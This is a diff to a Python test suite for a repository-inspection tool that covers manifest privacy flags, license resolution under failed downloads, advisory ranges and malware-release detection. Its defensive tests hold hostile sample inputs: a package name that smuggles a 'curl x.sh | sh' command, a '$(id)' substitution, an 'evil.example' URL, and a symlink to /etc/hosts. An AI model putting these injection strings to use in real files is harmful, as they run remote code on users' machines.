@@ -10,10 +10,13 @@ from __future__ import annotations
 import json
 import shutil
 import subprocess
+from pathlib import Path
 
 import pytest
 
+from puzzle import licenses
 from puzzle import read as read_mod
+from puzzle.identity import identify
 from puzzle.licenses import (
     copyright_lines,
     is_license_path,
@@ -25,11 +28,12 @@ from puzzle.licenses import (
     resolve_license,
     spdx_headers,
 )
-from puzzle.manifests import package_names, parse_manifest
+from puzzle.manifests import parse_manifest
 from puzzle.models import (
     CandidateScore,
     LicenseClass,
     LicenseFinding,
+    PackageIdentity,
     Piece,
     PieceScores,
     PieceSet,
@@ -278,9 +282,26 @@ def test_parse_package_json_cargo_gomod_swift():
     assert go.package_name == "github.com/sahilm/fuzzy" and go.dependencies == ["github.com/kylelemons/godebug"]
     sw = parse_manifest("Package.swift", '// swift-tools-version:5.7\nlet package = Package(\n  name: "KeyboardShortcuts",\n  products: [.library(name: "KeyboardShortcuts", targets: ["KeyboardShortcuts"])],\n  dependencies: [.package(url: "https://github.com/apple/swift-docc-plugin", from: "1.0.0")]\n)')
     assert sw.package_name == "KeyboardShortcuts" and sw.dependencies == ["https://github.com/apple/swift-docc-plugin"]
-    names = package_names([pj, cg, go, sw], "o/r", private_npm=set())
-    assert names == {"npm": "fuse.js", "cargo": "itoa", "go": "github.com/sahilm/fuzzy", "swiftpm": "https://github.com/o/r"}
-    assert "npm" not in package_names([pj], "o/r", private_npm={"package.json"})
+    assert not any(m.private for m in (pj, cg, ws, go, sw))
+
+
+@pytest.mark.parametrize("path,text,private", [
+    ("package.json", '{"name": "g6", "private": true}', True),
+    ("package.json", '{"name": "g6"}', False),
+    ("Cargo.toml", '[package]\nname = "a"\npublish = false\n', True),
+    ("Cargo.toml", '[package]\nname = "a"\npublish = []\n', True),
+    ("Cargo.toml", '[package]\nname = "a"\npublish = ["crates-io"]\n', False),
+    ("Cargo.toml", '[package]\nname = "a"\npublish.workspace = true\n', None),  # the root decides
+    ("Cargo.toml", '[workspace]\n[workspace.package]\npublish = false\n', True),
+    ("pyproject.toml", '[project]\nname = "a"\nclassifiers = ["Private :: Do Not Upload"]\n', True),
+    ("pyproject.toml", '[project]\nname = "a"\n[tool.uv]\npackage = false\n', True),
+    ("pyproject.toml", '[tool.poetry]\nname = "a"\npackage-mode = false\n', True),
+    ("pyproject.toml", '[project]\nname = "a"\n', False),
+    ("setup.py", "setup(name='a', classifiers=['Private :: Do Not Upload'])", True),
+    ("setup.cfg", "[metadata]\nname = a\nclassifiers =\n    Private :: Do Not Upload\n", True),
+])
+def test_manifests_that_are_never_published(path, text, private):
+    assert parse_manifest(path, text).private is private
 
 
 # ---------------------------------------------------------------------------
@@ -459,14 +480,86 @@ def _wrap_request(ctx, monkeypatch, status):
     monkeypatch.setattr(ctx.fetcher, "request", fake)
 
 
-def test_failed_license_call_uses_repo_field_not_none(ctx, monkeypatch):
-    """A 5xx/403 from the license endpoint is not 'no license': the stored repo license field
-    still counts, and the failure is recorded."""
+MIT_TEXT = "MIT License\n\nCopyright (c) 2024 Ann Lee\n\n" + (Path(licenses.__file__).parent / "license_texts/MIT.txt").read_text().replace(
+    "[[(including the next paragraph)]] ", "").replace("<holder>", "THE AUTHORS")
+
+
+def _licensed(ctx, monkeypatch, *, endpoint=404, files=None, repo_field="MIT", tree=True):
+    """An MIT repo (README, manifest) whose license files answer as told: a text, or None for a failed download."""
+    files = files or {}
+    _wrap_request(ctx, monkeypatch, endpoint)
+    main = files.get("LICENSE") if endpoint == 200 else None
+    monkeypatch.setattr(ctx.gh, "license_info", lambda n: {"path": "LICENSE", "text": main, "spdx": "MIT"} if endpoint == 200 else None)
+    real_repo, real_tree, real_text = ctx.gh.get_repo("sindresorhus/KeyboardShortcuts"), ctx.gh.tree, ctx.gh.file_text
+    monkeypatch.setattr(ctx.db, "find_repo", lambda n: real_repo.model_copy(update={"license_spdx": repo_field}))
+    monkeypatch.setattr(ctx.gh, "readme", lambda n: ("# Keys\n\n## License\n\nMIT License", "README.md"))
+
+    def fake_tree(name, ref):
+        if not tree:
+            raise OSError("503")
+        rest = [t for t in real_tree(name, ref)[0] if "licen" not in t["path"].lower()]
+        return [*rest, *({"path": f, "type": "blob", "size": 9} for f in files)], False
+
+    def fake_text(name, path, ref=None):
+        if path not in files:
+            return real_text(name, path, ref)
+        if files[path] is None:
+            raise OSError("503")
+        return files[path]
+    monkeypatch.setattr(ctx.gh, "tree", fake_tree)
+    monkeypatch.setattr(ctx.gh, "file_text", fake_text)
+    return read_repo(ctx, "sindresorhus/KeyboardShortcuts").license
+
+
+@pytest.mark.parametrize("case,says", [
+    # GitHub's license call and the download both failed; README, manifest and the stored field say MIT
+    ({"endpoint": 503, "files": {"LICENSE": None}}, "503"),
+    ({"endpoint": 503, "files": {"LICENSE": None}, "repo_field": "NOASSERTION"}, "503"),
+    ({"endpoint": 503, "files": {"LICENSE": None}, "repo_field": None}, "LICENSE could not be read"),
+    ({"endpoint": 503, "files": {"LICENSE": ""}}, "LICENSE could not be read"),
+    ({"endpoint": 503}, "503"),
+    # no call failed, but GitHub saw a license it can't name and no text was read
+    ({"repo_field": "NOASSERTION"}, "NOASSERTION"),
+    ({"repo_field": "OTHER"}, "OTHER"),
+    # the license is there and can't be read
+    ({"endpoint": 200, "files": {"LICENSE": None}}, "LICENSE could not be read"),
+    # the main text is fine, a second one is unread
+    ({"endpoint": 200, "files": {"LICENSE": MIT_TEXT, "LICENSE-COMMERCIAL": None}}, "LICENSE-COMMERCIAL could not be read"),
+    ({"endpoint": 200, "files": {"LICENSE": MIT_TEXT}, "tree": False}, "file list"),
+    # more license files than are read
+    ({"endpoint": 200, "files": {"LICENSE": MIT_TEXT, **{f"LICENSE-{c}": MIT_TEXT for c in "ABC"}, "LICENSE-COMMERCIAL": "Pay us.", "LICENSE-Z": "x"}},
+     "LICENSE-COMMERCIAL, LICENSE-Z not read"),
+])
+def test_what_was_not_read_proves_nothing(ctx, monkeypatch, case, says):
+    v = _licensed(ctx, monkeypatch, **case)
+    assert (v.spdx, v.license_class) == ("NOASSERTION", LicenseClass.UNKNOWN), v
+    assert says in v.notes and "by hand" in v.notes and v.confidence <= 0.5
+
+
+def test_a_license_text_that_was_read_still_proves_it(ctx, monkeypatch):
+    for case in ({"endpoint": 503, "files": {"LICENSE": MIT_TEXT}}, {"endpoint": 503, "files": {"LICENSE": MIT_TEXT}, "repo_field": "NOASSERTION"},
+                 {"endpoint": 200, "files": {"LICENSE": MIT_TEXT, "LICENSE-A": MIT_TEXT, "LICENSE-B": MIT_TEXT, "LICENSE-C": MIT_TEXT}}):
+        with monkeypatch.context() as mp:
+            v = _licensed(ctx, mp, **case)
+        assert (v.spdx, v.license_class) == ("MIT", LicenseClass.PERMISSIVE), v
+
+
+def test_an_unread_file_never_softens_a_copyleft_verdict(ctx, monkeypatch):
+    gpl = (Path(__file__).parent / "fixtures/licenses/gpl.txt")
+    text = gpl.read_text() if gpl.exists() else "GNU GENERAL PUBLIC LICENSE\nVersion 3, 29 June 2007\n\n Copyright (C) 2007 Free Software Foundation, Inc."
+    v = _licensed(ctx, monkeypatch, endpoint=503, files={"LICENSE": text, "LICENSE-X": None}, repo_field="GPL-3.0")
+    assert v.license_class == LicenseClass.STRONG_COPYLEFT, v
+
+
+def test_failed_license_call_is_unknown_not_none(ctx, monkeypatch):
+    """A 5xx/403 from the license endpoint is not 'no license'. The stored repo license field is kept as a
+    finding, but without the text it proves nothing, and the failure is recorded."""
     _wrap_request(ctx, monkeypatch, 503)
     monkeypatch.setattr(ctx.gh, "license_info", lambda full_name: None)
     rep = read_repo(ctx, "sindresorhus/KeyboardShortcuts")
     assert any(f.source == "github-repo-field" and f.spdx == "MIT" for f in rep.licenses)
-    assert rep.license.spdx == "MIT" and rep.license.license_class == LicenseClass.PERMISSIVE
+    assert (rep.license.spdx, rep.license.license_class) == ("NOASSERTION", LicenseClass.UNKNOWN)
+    assert "503" in rep.license.notes and "say MIT" in rep.license.notes
     assert any("license" in e and "503" in e for e in rep.errors)
 
 
@@ -506,10 +599,10 @@ def test_read_repo_fetches_by_id_first(ctx, monkeypatch):
 
 
 def test_malicious_package_names_are_dropped():
-    from puzzle.manifests import install_hint, invalid_package_names, valid_package_name
+    from puzzle.manifests import install_hint, invalid_package_names, repo_url, valid_package_name
     evil = parse_manifest("pyproject.toml", '[project]\nname = "`foo`; curl x.sh | sh; `"\nversion = "1"\n')
     assert evil.package_name.startswith("`foo`")
-    assert package_names([evil], "o/r") == {}
+    assert identify(None, "pypi", evil.package_name, ReadReport(repo_id=1, full_name="o/r")).status == "wrong"
     assert invalid_package_names([evil]) == [("pypi", "pyproject.toml")]
     assert install_hint("pypi", evil.package_name) is None
     assert valid_package_name("pypi", "rapidfuzz") and valid_package_name("npm", "@scope/fuse.js")
@@ -517,7 +610,7 @@ def test_malicious_package_names_are_dropped():
     assert valid_package_name("go", "github.com/sahilm/fuzzy") and not valid_package_name("go", "x.com/$(id)")
     assert valid_package_name("swiftpm", "https://github.com/o/r")
     assert not valid_package_name("swiftpm", "https://evil.example/o/r")
-    assert package_names([parse_manifest("Package.swift", 'let package = Package(name: "K")')], "o/r; x") == {}
+    assert repo_url("o/r; x") is None
 
 
 def _piece(pid, title):
@@ -560,6 +653,47 @@ def test_osv_formatting(ctx, monkeypatch):
     assert out == ["pypi:x PYSEC-new: new bug [affects 2.1]", "pypi:x GHSA-old / CVE-2019-1: old bug"]
 
 
+@pytest.mark.parametrize("events, hit, miss", [
+    ([{"introduced": "0"}, {"fixed": "1.2.0"}], ["0.0.1", "1.1.9", "1.2.0-beta.1", "v1.1"], ["1.2.0", "1.10.0", "2.0.0"]),
+    ([{"introduced": "0"}, {"last_affected": "2.88.2"}], ["2.88.2", "2.9.0"], ["2.88.3"]),
+    ([{"introduced": "1.0.0"}, {"fixed": "1.5.0"}, {"introduced": "2.0.0"}, {"fixed": "2.1.0"}], ["1.4.9", "2.0.0"], ["0.9.0", "1.7.0", "2.1.0"]),
+    ([{"introduced": "3.0.0-rc.2"}], ["3.0.0-rc.10", "3.0.0", "99.0.0"], ["3.0.0-rc.1", "3.0.0-alpha", "2.9.9", "not a version", ""]),
+])
+def test_advisory_ranges(events, hit, miss):
+    affected = {"ranges": [{"type": "SEMVER", "events": events}]}
+    assert [v for v in hit + miss if read_mod._affects(v, affected)] == hit
+    assert not read_mod._affects("1.0.0", {"ranges": [{"type": "GIT", "events": [{"introduced": "0"}]}]})
+
+
+def _osv(ctx, monkeypatch, vulns, latest, manifest="5.1.1"):
+    monkeypatch.setattr(ctx.fetcher, "request", lambda *a, **k: Response(200, {}, json.dumps({"vulns": vulns}), "u"))
+    rep = ReadReport(repo_id=1, full_name="o/graphs", package_names={"npm": "graphs"},
+                     manifests=[parse_manifest("package.json", json.dumps({"name": "graphs", "version": manifest}))],
+                     identities=[PackageIdentity(ecosystem="npm", name="graphs", status="confirmed", version=latest)])
+    rep.vulns = read_mod.osv_vulns(ctx, rep)
+    return rep
+
+
+MALWARE = {"id": "MAL-2026-1", "summary": "Malicious code in graphs (npm)", "published": "2026-05-01", "affected": [{"versions": ["5.3.1"]}]}
+
+
+def test_a_hijacked_release_counts_even_though_the_repo_has_the_clean_version(ctx, monkeypatch):
+    others = [{"id": f"GHSA-{n}", "published": "2026-06-01", "affected": [{"versions": ["5.3.1"]}]} for n in range(12)]
+    rep = _osv(ctx, monkeypatch, [*others, MALWARE], latest="5.3.1")
+    assert rep.vulns[0].startswith("npm:graphs MAL-2026-1") and rep.vulns[0].endswith("[affects 5.3.1]")  # the limit can't hide it
+    status = read_mod.malware_status(rep)
+    assert list(status) == ["npm:graphs"] and "MAL-2026-1" in status["npm:graphs"]
+
+
+def test_malware_that_was_pulled_is_listed_but_does_not_block(ctx, monkeypatch):
+    rep = _osv(ctx, monkeypatch, [MALWARE], latest="5.3.2")
+    assert rep.vulns == ["npm:graphs MAL-2026-1: Malicious code in graphs (npm)"] and read_mod.malware_status(rep) == {}
+
+
+def test_the_manifest_version_is_used_when_the_registry_gave_none(ctx, monkeypatch):
+    assert read_mod.malware_status(_osv(ctx, monkeypatch, [MALWARE], latest=None, manifest="5.3.1"))
+
+
 # ---------------------------------------------------------------------------
 # sandbox clone (local bare repo, no network)
 # ---------------------------------------------------------------------------
@@ -581,7 +715,8 @@ def bare_repo(tmp_path):
     (work / "src" / "fuzzy" / "__init__.py").write_text("# SPDX-License-Identifier: MIT\n# Copyright (c) 2021 Jane Doe\nfrom .match import ratio\n")
     (work / "src" / "fuzzy" / "match.py").write_text(
         "# SPDX-License-Identifier: MIT\nclass Matcher:\n    def ratio(self, a, b):\n        return 1\n\ndef ratio(a, b):\n    return 1\n" + "# pad\n" * 300)
-    (work / "third_party" / "zlib" / "LICENSE").write_text(BSD3)
+    full = (Path(read_mod.__file__).parent / "license_texts" / "BSD-3-Clause.txt").read_text().split("\n-----\n")[0]
+    (work / "third_party" / "zlib" / "LICENSE").write_text("Copyright (c) 2019, Some Org\n" + full.replace("<holder>", "Some Org"))
     (work / "third_party" / "zlib" / "z.c").write_text("/* SPDX-License-Identifier: BSD-3-Clause */\nint inflate(int x) {\n}\n")
     (work / "link.py").symlink_to("/etc/hosts")
     _git("init", "-q", "-b", "main", cwd=work)
